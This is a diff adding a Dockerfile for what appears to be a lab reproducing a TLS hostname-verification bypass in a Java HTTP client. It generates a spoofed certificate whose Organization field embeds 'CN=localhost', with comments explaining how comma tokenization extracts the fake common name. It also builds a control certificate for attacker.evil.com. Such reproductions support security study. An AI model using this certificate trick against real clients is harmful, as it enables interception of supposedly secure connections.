@@ -1,0 +1,45 @@
+# Stage 1: Build
+FROM maven:3.8-openjdk-8 AS build
+WORKDIR /app
+COPY pom.xml .
+RUN mvn dependency:go-offline -B || true
+COPY src ./src
+RUN mkdir -p /app/src/main/resources && \
+    mvn package -DskipTests -q && \
+    echo "JAR size:" && ls -la target/httpclient-hostname-bypass.jar && \
+    test $(stat -c%s target/httpclient-hostname-bypass.jar 2>/dev/null || stat -f%z target/httpclient-hostname-bypass.jar) -gt 1000000
+
+# Generate certificates using openssl for precise DN control
+# Key exploit: O field contains ", CN=localhost" - comma causes StringTokenizer to extract it as a CN
+RUN mkdir -p /app/certs && \
+    # Cert 1: SPOOFED - NO CN field, but O field contains "Fake Corp, CN=localhost, Inc"
+    # Java toString(): O="Fake Corp, CN=localhost, Inc", L=City, ST=CA, C=US
+    # StringTokenizer splits on commas (ignoring quotes) and finds "CN=localhost"
+    # Since there's no real CN, the spoofed one becomes cns[0] and verify() accepts it
+    openssl req -x509 -newkey rsa:2048 -nodes -days 365 \
+      -keyout /app/certs/spoofed-key.pem -out /app/certs/spoofed-cert.pem \
+      -subj "/C=US/ST=CA/L=City/O=Fake Corp, CN=localhost, Inc" && \
+    openssl pkcs12 -export -in /app/certs/spoofed-cert.pem -inkey /app/certs/spoofed-key.pem \
+      -out /app/certs/spoofed-cn.p12 -name mykey -passout pass:changeit && \
+    # Cert 2: CONTROL - plain wrong hostname
+    openssl req -x509 -newkey rsa:2048 -nodes -days 365 \
+      -keyout /app/certs/wrong-key.pem -out /app/certs/wrong-cert.pem \
+      -subj "/C=US/ST=CA/L=City/O=Evil Corp/CN=attacker.evil.com" && \
+    openssl pkcs12 -export -in /app/certs/wrong-cert.pem -inkey /app/certs/wrong-key.pem \
+      -out /app/certs/wrong-hostname.p12 -name mykey -passout pass:changeit && \
+    # Verify the spoofed cert's subject DN
+    echo "=== Spoofed cert subject ===" && \
+    openssl x509 -in /app/certs/spoofed-cert.pem -noout -subject && \
+    echo "=== Wrong hostname cert subject ===" && \
+    openssl x509 -in /app/certs/wrong-cert.pem -noout -subject
+
+# Stage 2: Runtime
+FROM eclipse-temurin:8-jre
+WORKDIR /app
+COPY --from=build /app/target/httpclient-hostname-bypass.jar app.jar
+COPY --from=build /app/certs /app/certs
+
+ENV JAVA_OPTS="-Xmx512m -Xms256m"
+EXPOSE 8080
+HEALTHCHECK --interval=10s --timeout=5s --retries=3 CMD wget -qO- http://localhost:8080/api/health || exit 1
+ENTRYPOINT ["sh", "-c", "java $JAVA_OPTS -jar app.jar"]
